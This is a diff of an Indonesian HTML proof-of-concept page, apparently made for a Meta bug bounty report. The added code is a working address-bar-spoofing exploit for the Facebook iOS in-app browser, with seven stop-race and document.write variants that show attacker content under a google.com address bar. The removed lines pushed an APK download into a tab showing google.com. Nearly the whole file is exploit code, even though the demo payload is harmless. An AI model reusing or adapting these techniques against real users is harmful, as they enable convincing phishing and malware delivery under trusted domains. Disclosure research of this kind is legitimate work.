@@ -1,32 +1,424 @@
 <!DOCTYPE html>
 <html lang="id">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>PoC Insecure Download Handling</title>
-    <style>
-        body { font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; background: #f0f0f0; }
-        .btn { background-color: #4CAF50; border: none; color: white; padding: 20px 40px; font-size: 18px; border-radius: 8px; cursor: pointer; box-shadow: 0 4px 6px rgba(0,0,0,0.1); }
-        .btn:active { background-color: #45a049; transform: translateY(2px); }
-    </style>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark">
+<title>PoC Stop-Race — Address Bar Spoofing (Port 443)</title>
+<!--
+  AUTHORIZED RESEARCH PoC
+  Konteks : Meta Bug Bounty, laporan #1028403566843320 (follow-up incomplete fix #699975203019493)
+  Strategi: TIDAK menyentuh port non-standar (sudah ditambal). Semua varian memakai
+            https://www.google.com/ port standar 443, lalu mencegah navigasi commit
+            dengan window.stop() berulang (stop-race), sehingga:
+            - address bar menampilkan google.com (diperbarui saat navigasi dimulai)
+            - jendela tetap blank dan masih mewarisi origin opener -> document.write legal
+  Batasan : payload HANYA halaman demo "This is NOT Google!" — tanpa form kredensial,
+            tanpa exfiltration, tanpa penargetan pengguna nyata.
+-->
+<style>
+:root{--bg:#0f1115;--panel:#171b23;--line:#2a3040;--txt:#e8eaf0;--dim:#9aa3b2;--ok:#3ddc84;--err:#ff5c69;--warn:#ffb84d;--info:#6ab7ff;--acc:#9b7dff}
+*{box-sizing:border-box}
+html,body{margin:0}
+body{background:var(--bg);color:var(--txt);font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Arial,sans-serif;font-size:clamp(14px,2.7vw,16px);line-height:1.55;padding:0 0 40px}
+.wrap{max-width:720px;margin:0 auto;padding:clamp(12px,3.5vw,24px)}
+.banner{background:#2b1d02;border:1px solid #8a6a1c;color:#ffd479;border-radius:10px;padding:10px 14px;font-size:clamp(12px,2.6vw,13.5px);margin-bottom:16px}
+h1{font-size:clamp(18px,4.6vw,26px);margin:0 0 6px}
+h2{font-size:clamp(15px,3.6vw,19px);margin:24px 0 8px;color:var(--acc)}
+h2:first-of-type{margin-top:14px}
+.sub{color:var(--dim);font-size:clamp(12px,2.8vw,14px);margin:0 0 8px}
+ol{padding-left:20px;margin:6px 0;color:var(--dim);font-size:clamp(12px,2.8vw,14px)}
+.legend{border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:10px 0 4px;color:var(--dim);font-size:clamp(11.5px,2.6vw,13.5px);display:grid;gap:6px}
+.btn{display:block;width:100%;text-align:left;background:var(--panel);color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:7px 0;font-size:clamp(13px,2.9vw,15px);cursor:pointer}
+.btn:active{background:#1f2533}
+.tag{display:inline-block;font-size:10.5px;letter-spacing:.4px;color:var(--acc);border:1px solid var(--acc);border-radius:6px;padding:0 6px;margin-right:8px;vertical-align:1px}
+.btn small{display:block;color:var(--dim);font-size:clamp(11px,2.5vw,12.5px);margin-top:2px}
+.row{display:flex;gap:8px}
+.row .btn{flex:1}
+#log{background:#0a0c10;border:1px solid var(--line);border-radius:10px;padding:10px 12px;max-height:46vh;overflow:auto;font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;font-size:clamp(11px,2.5vw,13px);white-space:pre-wrap;word-break:break-word}
+.l-ok{color:var(--ok)}.l-err{color:var(--err)}.l-warn{color:var(--warn)}.l-info{color:var(--info)}.l-dim{color:var(--dim)}
+textarea{width:100%;background:#0a0c10;color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px;font-family:ui-monospace,monospace;font-size:12px;line-height:1.5}
+#notes{min-height:200px;margin:8px 0 4px}
+#copyout{min-height:140px;margin-top:10px;display:none}
+code{color:var(--info)}
+@media (max-width:640px){.row{flex-direction:column}}
+</style>
 </head>
 <body>
+<div class="wrap">
+  <div class="banner"><b>AUTHORIZED RESEARCH</b> — PoC untuk laporan Meta Bug Bounty #1028403566843320. Gunakan hanya untuk pengujian Anda sendiri; jangan diarahkan ke pengguna nyata.</div>
+  <h1>PoC Stop-Race — Port Standar 443</h1>
+  <p class="sub">Semua varian memakai <code>https://www.google.com/</code> (tanpa port aneh) dan mencegah navigasi selesai dengan <code>window.stop()</code> berulang, lalu menulis ke jendela yang masih blank.</p>
 
-    <button class="btn" onclick="triggerSpoof()">Download Update dari Google</button>
+  <h2>Cara pakai</h2>
+  <ol>
+    <li>Upload file ini ke repo GitHub Pages Anda (mis. <code>spoof/poc_stop_race.html</code>), buka lewat in-app browser FB/IG, bukan Safari.</li>
+    <li>Rekam layar SEBELUM tap. Jalankan varian satu per satu; tutup jendela hasil sebelum tes berikutnya.</li>
+    <li><b>Definisi spoof berhasil: address bar = google.com DAN konten = halaman PoC.</b> Kalau bar bukan google.com, catat apa yang tampil — itu data penting.</li>
+    <li>Isi templat catatan di bawah, salin, dan kirimkan kembali ke saya bersama log.</li>
+  </ol>
 
-    <script>
-        function triggerSpoof() {
-            // 1. Membuka tab baru ke situs terpercaya (Target)
-            const targetWindow = window.open('https://www.google.com', 'spoof_tab');
+  <h2>Cara membaca log</h2>
+  <div class="legend">
+    <div><span class="l-ok">write BERHASIL</span> — tulisan masuk; dokumen masih same-origin. Cek visual: bar + konten.</div>
+    <div><span class="l-err">write GAGAL: SecurityError</span> — dokumen sudah cross-origin / terkunci.</div>
+    <div><span class="l-warn">stop() error</span> — navigasi sudah commit pada detik itu (batas atas jendela race).</div>
+    <div><span class="l-info">probe SAME-ORIGIN / CROSS-ORIGIN</span> — status akses dokumen pada titik waktu tersebut.</div>
+  </div>
 
-            // 2. Memberikan jeda waktu (5 detik) agar navigasi selesai
-            setTimeout(function() {
-                // 3. Memicu download file berbahaya ke tab yang sama ('spoof_tab')
-                // Pastikan path ke file .apk sudah benar sesuai lokasi hosting Anda
-                window.open('test.apk', 'spoof_tab');
-            }, 5000);
-        }
-    </script>
+  <h2>Varian uji</h2>
+  <div id="variants"></div>
 
+  <div class="row">
+    <button class="btn" id="b-stop">Stop semua interval</button>
+    <button class="btn" id="b-probe">Probe jendela terakhir</button>
+  </div>
+  <div class="row">
+    <button class="btn" id="b-copy">Salin log</button>
+    <button class="btn" id="b-clear">Bersihkan log</button>
+  </div>
+  <textarea id="copyout" readonly spellcheck="false"></textarea>
+
+  <h2>Templat catatan hasil (isi manual)</h2>
+  <textarea id="notes" spellcheck="false">
+LAPORAN #1028403566843320 - hasil uji stop-race (port standar 443)
+App/versi   : Facebook iOS [isi versi persis]
+Perangkat   : [model] / iOS [versi persis]
+Tanggal uji :
+
+V1 stop-race + write @400ms  : write=OK/GAGAL | bar=google? YA/TIDAK | konten tampil? YA/TIDAK
+V2 stop-race + write-hammer  : ok=__ gagal=__ | bar=? | konten?
+V3 blank -> write -> assign-hammer : bar=? | konten bertahan? YA/TIDAK
+V4 dua-tap                   : write=OK/GAGAL | bar=? | konten?
+V5 diag                      : terkunci pada t=___ms / tetap SAME-ORIGIN
+V6 cache-buster              : ok=__ gagal=__ | bar=? | konten?
+V7 iframe                    : write=OK/GAGAL
+
+Kesimpulan :
+</textarea>
+  <div class="row">
+    <button class="btn" id="b-notes">Salin templat terisi</button>
+    <button class="btn" id="b-reset">Kembalikan templat</button>
+  </div>
+
+  <h2>Log</h2>
+  <div id="log"></div>
+</div>
+
+<script>
+'use strict';
+
+function payloadHTML() {
+  return '<div style="text-align:center;font-family:Arial,Helvetica,sans-serif;background:#fff;color:#202124;min-height:100vh;padding-top:60px;">'
+    + '<img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_160x56dp.png" alt="Google" style="margin-bottom:24px" onerror="this.style.display=\'none\'">'
+    + '<h1 style="color:#d93025;font-size:28px;margin:8px 0;">This is NOT Google!</h1>'
+    + '<p style="margin:6px 16px;">Halaman ini BUKAN google.com — seluruh konten di bawah kendali attacker, tetapi address bar menampilkan google.com.</p>'
+    + '<p style="color:#5f6368;">PoC #1028403566843320 · ditulis: ' + new Date().toISOString() + '</p>'
+    + '</div>';
+}
+
+if (location.hash === '#payload') {
+  document.body.innerHTML = payloadHTML();
+  document.title = 'Google';
+} else {
+
+var G = 'https://www.google.com/';
+var t0 = Date.now();
+var logEl = document.getElementById('log');
+var logs = [];
+try { logs = JSON.parse(localStorage.getItem('poclog2') || '[]') || []; } catch (e) { logs = []; }
+
+function save() { try { localStorage.setItem('poclog2', JSON.stringify(logs.slice(-600))); } catch (e) {} }
+function stamp() { return '[+' + ((Date.now() - t0) / 1000).toFixed(1) + 's] '; }
+function render(line) {
+  var s = document.createElement('div');
+  s.className = 'l-' + (line.c || 'dim');
+  s.textContent = line.t + line.m;
+  logEl.appendChild(s);
+  logEl.scrollTop = logEl.scrollHeight;
+}
+function log(msg, cls) {
+  var line = { t: stamp(), m: msg, c: cls || 'dim' };
+  logs.push(line);
+  if (logs.length > 600) logs = logs.slice(-600);
+  save();
+  render(line);
+}
+
+var lastWin = null;
+var timers = [];
+
+function openWin(url, label) {
+  var w = window.open(url);
+  if (w) lastWin = w;
+  else log(label + ' → window.open diblokir / null', 'err');
+  return w;
+}
+
+function tryWrite(win, label, quiet) {
+  try {
+    win.document.write(payloadHTML());
+    win.document.close();
+    if (!quiet) log(label + ' → document.write BERHASIL (cek bar + konten jendela baru)', 'ok');
+    return true;
+  } catch (e) {
+    if (!quiet) log(label + ' → write GAGAL: ' + e.name + ' (' + e.message + ')', 'err');
+    return false;
+  }
+}
+
+function probe(win, label) {
+  if (!win) { log(label + ' → tidak ada referensi jendela', 'warn'); return; }
+  try {
+    var rs = win.document.readyState;
+    var href;
+    try { href = win.location.href; } catch (e2) { href = 'SEC_ERR(cross-origin)'; }
+    log(label + ' → readyState=' + rs + ' | location=' + href + ' | SAME-ORIGIN (bisa ditulis)', 'info');
+  } catch (e) {
+    log(label + ' → CROSS-ORIGIN (' + e.name + ') → write tidak mungkin', 'warn');
+  }
+}
+
+/* V1 — inti: stop-race (40–800ms) + write tertunda @400ms */
+function v1() {
+  log('V1: stop-race di google.com (443) + write @400ms', 'info');
+  var w = openWin(G, 'V1');
+  if (!w) return;
+  var s0 = Date.now();
+  var stopped = 0;
+  var id = setInterval(function () {
+    var dt = Date.now() - s0;
+    if (dt > 800) { clearInterval(id); log('V1: fase stop selesai (' + stopped + 'x stop())', 'info'); return; }
+    if (dt < 40) return;
+    try { w.stop(); stopped++; } catch (e) {
+      clearInterval(id);
+      log('V1: stop() error @' + dt + 'ms (' + e.name + ') → navigasi sudah commit', 'warn');
+    }
+  }, 8);
+  timers.push(id);
+  setTimeout(function () {
+    if (tryWrite(w, 'V1 (write @400ms)')) probe(w, 'V1 post-write');
+  }, 400);
+}
+
+/* V2 — stop-race + write-hammer tiap 8ms (0–800ms) */
+function v2() {
+  log('V2: stop-race + write-hammer tiap 8ms (0–800ms)', 'info');
+  var w = openWin(G, 'V2');
+  if (!w) return;
+  var s0 = Date.now();
+  var ok = 0, fail = 0;
+  var id = setInterval(function () {
+    var dt = Date.now() - s0;
+    if (dt > 800) {
+      clearInterval(id);
+      log('V2 selesai: write ok=' + ok + ' gagal=' + fail + (ok ? ' → write TERAKHIR yang kemungkinan tampak' : ' → jalur ini tertutup'), ok ? 'ok' : 'err');
+      return;
+    }
+    try { w.stop(); } catch (e) {}
+    try { w.document.write(payloadHTML()); w.document.close(); ok++; if (ok === 1) log('V2: write PERTAMA berhasil @' + dt + 'ms', 'ok'); } catch (e) { fail++; }
+  }, 8);
+  timers.push(id);
+}
+
+/* V3 — about:blank → write instan → assign-hammer google.com tiap 10ms */
+function v3() {
+  log('V3: about:blank → write instan → assign-hammer google.com tiap 10ms', 'info');
+  var w = openWin('about:blank', 'V3');
+  if (!w) return;
+  tryWrite(w, 'V3 (about:blank)');
+  var id = setInterval(function () {
+    try { w.location.assign(G); } catch (e) { log('V3: assign error (' + e.name + ') → hammer dihentikan', 'warn'); clearInterval(id); return; }
+    tryWrite(w, '', true);
+  }, 10);
+  timers.push(id);
+  log('V3: hammer aktif — bar harus google.com; amati apakah konten bertahan saat navigasi di-restart terus', 'info');
+}
+
+/* V4 — dua tap: buka + stop @20ms, lalu write manual */
+var v4win = null;
+var v4stage = 0;
+function v4() {
+  if (v4stage === 0) {
+    log('V4 tahap 1: buka google.com + stop() @20ms — TAP LAGI tombol ini untuk menulis', 'info');
+    var w = openWin(G, 'V4');
+    if (!w) return;
+    v4win = w;
+    setTimeout(function () {
+      try { w.stop(); log('V4: stop() @20ms terkirim', 'info'); }
+      catch (e) { log('V4: stop() error (' + e.name + ') → sudah commit', 'warn'); }
+    }, 20);
+    v4stage = 1;
+  } else {
+    log('V4 tahap 2: write post-settle (dokumen setelah stop)', 'info');
+    if (v4win) {
+      if (tryWrite(v4win, 'V4 (post-settle)')) probe(v4win, 'V4 probe');
+    } else {
+      log('V4: jendela tahap 1 tidak ada', 'warn');
+    }
+    v4stage = 0;
+  }
+}
+
+/* V5 — diagnostik: stop @30ms lalu sampling writable tiap 50ms (2,5 detik) */
+function v5() {
+  log('V5 DIAG: stop() @30ms, lalu sampling akses dokumen tiap 50ms (2,5 detik)', 'info');
+  var w = openWin(G, 'V5');
+  if (!w) return;
+  setTimeout(function () {
+    try { w.stop(); log('V5: stop() @30ms terkirim', 'info'); }
+    catch (e) { log('V5: stop() error (' + e.name + ') → sudah commit sebelum 30ms', 'warn'); }
+  }, 30);
+  var n = 0;
+  var id = setInterval(function () {
+    n++;
+    var t = n * 50;
+    try {
+      var rs = w.document.readyState;
+      var href;
+      try { href = w.location.href; } catch (e2) { href = 'SEC_ERR'; }
+      log('V5 t=' + t + 'ms → readyState=' + rs + ' | location=' + href + ' | SAME-ORIGIN', 'info');
+    } catch (e) {
+      log('V5 t=' + t + 'ms → CROSS-ORIGIN (' + e.name + ') → dokumen terkunci pada t=' + t + 'ms', 'warn');
+      clearInterval(id);
+      return;
+    }
+    if (n >= 50) { clearInterval(id); log('V5: tetap SAME-ORIGIN sampai 2,5 detik — jendela race SANGAT terbuka', 'ok'); }
+  }, 50);
+  timers.push(id);
+}
+
+/* V6 — seperti V2 tapi URL cache-buster agar commit tidak instan */
+function v6() {
+  var url = G + '?poc=' + Date.now();
+  log('V6: stop-race + write-hammer pada URL cache-buster: ' + url, 'info');
+  var w = openWin(url, 'V6');
+  if (!w) return;
+  var s0 = Date.now();
+  var ok = 0, fail = 0;
+  var id = setInterval(function () {
+    var dt = Date.now() - s0;
+    if (dt > 800) {
+      clearInterval(id);
+      log('V6 selesai: write ok=' + ok + ' gagal=' + fail + (ok ? ' → write TERAKHIR yang kemungkinan tampak' : ' → jalur ini tertutup'), ok ? 'ok' : 'err');
+      return;
+    }
+    try { w.stop(); } catch (e) {}
+    try { w.document.write(payloadHTML()); w.document.close(); ok++; if (ok === 1) log('V6: write PERTAMA berhasil @' + dt + 'ms', 'ok'); } catch (e) { fail++; }
+  }, 8);
+  timers.push(id);
+}
+
+/* V7 — diagnostik iframe: apakah patch hanya di level window? */
+function v7() {
+  log('V7 DIAG: iframe src=google.com → stop-race → write @400ms (uji cakupan patch)', 'info');
+  var f = document.createElement('iframe');
+  f.style.cssText = 'position:fixed;right:0;bottom:0;width:80px;height:60px;border:1px solid #333;opacity:.6';
+  f.src = G;
+  document.body.appendChild(f);
+  var s0 = Date.now();
+  var id = setInterval(function () {
+    var dt = Date.now() - s0;
+    if (dt < 40) return;
+    if (dt > 800) { clearInterval(id); log('V7: fase stop selesai', 'info'); return; }
+    try { f.contentWindow.stop(); } catch (e) {
+      clearInterval(id);
+      log('V7: stop() iframe error @' + dt + 'ms (' + e.name + ') → frame sudah commit', 'warn');
+    }
+  }, 8);
+  timers.push(id);
+  setTimeout(function () {
+    try {
+      f.contentDocument.write(payloadHTML());
+      f.contentDocument.close();
+      log('V7: write ke IFRAME BERHASIL → patch hanya level window; celah origin masih ada di frame', 'ok');
+    } catch (e) {
+      log('V7: write iframe GAGAL: ' + e.name + ' → patch berlaku juga untuk frame', 'err');
+    }
+  }, 400);
+}
+
+var VARIANTS = [
+  { tag: 'INTI', title: 'V1 — Stop-race + write @400ms', desc: 'Buka google.com 443, stop() berulang 40–800ms agar tidak commit, tulis payload di tengah jendela race.', fn: function(){ v1(); } },
+  { tag: 'INTI', title: 'V2 — Stop-race + write-hammer', desc: 'Write tiap 8ms selama race — siapa pun milidetik yang writable, konten masuk.', fn: function(){ v2(); } },
+  { tag: 'SURVIVAL', title: 'V3 — blank → write → assign-hammer', desc: 'about:blank pasti writable; navigasi di-restart tiap 10ms agar tak pernah commit. Uji bar + kelangsungan konten.', fn: function(){ v3(); } },
+  { tag: 'MANUAL', title: 'V4 — Dua tap (stop @20ms lalu write)', desc: 'Tap 1: buka + stop. Tap 2: write setelah dokumen settle. Patch mungkin hanya mengawasi navigasi aktif.', fn: function(){ v4(); } },
+  { tag: 'DIAG', title: 'V5 — Timeline writable setelah stop', desc: 'Sampling tiap 50ms: kapan dokumen terkunci? Kalau tetap SAME-ORIGIN, jendela race terbuka lebar.', fn: function(){ v5(); } },
+  { tag: 'INTI', title: 'V6 — Stop-race + cache-buster', desc: 'Sama seperti V2, URL ?poc=acak agar respons tidak instan dari cache (jendela race lebih besar).', fn: function(){ v6(); } },
+  { tag: 'DIAG', title: 'V7 — Uji cakupan patch via iframe', desc: 'Mekanik sama di dalam iframe. Write iframe berhasil = patch hanya di level window (data root-cause untuk laporan).', fn: function(){ v7(); } }
+];
+
+var box = document.getElementById('variants');
+VARIANTS.forEach(function (v) {
+  var b = document.createElement('button');
+  b.className = 'btn';
+  b.innerHTML = '<span class="tag">' + v.tag + '</span>' + v.title + (v.desc ? '<small>' + v.desc + '</small>' : '');
+  b.addEventListener('click', function () {
+    try { v.fn(); } catch (e) { log(v.tag + ' → error: ' + e.name + ' (' + e.message + ')', 'err'); }
+  });
+  box.appendChild(b);
+});
+
+document.getElementById('b-stop').addEventListener('click', function () {
+  var n = timers.length;
+  timers.forEach(function (id) { clearInterval(id); });
+  timers.length = 0;
+  log('Semua interval dihentikan (' + n + ')', 'info');
+});
+
+document.getElementById('b-probe').addEventListener('click', function () {
+  probe(lastWin, 'PROBE jendela terakhir');
+});
+
+document.getElementById('b-copy').addEventListener('click', function () {
+  var txt = logs.map(function (l) { return l.t + l.m; }).join('\n');
+  var ta = document.getElementById('copyout');
+  ta.style.display = 'block';
+  ta.value = txt;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(txt).then(
+      function () { log('Log tersalin ke clipboard', 'ok'); },
+      function () { log('Clipboard diblokir — salin manual dari kotak di bawah', 'warn'); }
+    );
+  } else {
+    log('Clipboard API tidak tersedia — salin manual dari kotak di bawah', 'warn');
+  }
+});
+
+document.getElementById('b-clear').addEventListener('click', function () {
+  logs = [];
+  save();
+  logEl.innerHTML = '';
+  log('Log dibersihkan', 'info');
+});
+
+var NOTES_DEFAULT = document.getElementById('notes').value;
+document.getElementById('b-notes').addEventListener('click', function () {
+  var txt = document.getElementById('notes').value;
+  var ta = document.getElementById('copyout');
+  ta.style.display = 'block';
+  ta.value = txt;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(txt).then(
+      function () { log('Templat tersalin ke clipboard', 'ok'); },
+      function () { log('Clipboard diblokir — salin manual dari kotak di bawah', 'warn'); }
+    );
+  } else {
+    log('Clipboard API tidak tersedia — salin manual dari kotak di bawah', 'warn');
+  }
+});
+document.getElementById('b-reset').addEventListener('click', function () {
+  document.getElementById('notes').value = NOTES_DEFAULT;
+  log('Templat dikembalikan ke awal', 'info');
+});
+
+logs.forEach(render);
+log('PoC stop-race dibuka · ' + new Date().toISOString(), 'info');
+log('UA: ' + navigator.userAgent, 'dim');
+log('Prinsip: bar menampilkan google.com saat navigasi DIMULAI; stop() mencegah commit; dokumen blank tetap same-origin → write legal.', 'info');
+log('Petunjuk: write BERHASIL belum tentu spoof tampil — selalu cek bar DAN konten jendela baru.', 'warn');
+
+}
+</script>
 </body>
 </html>
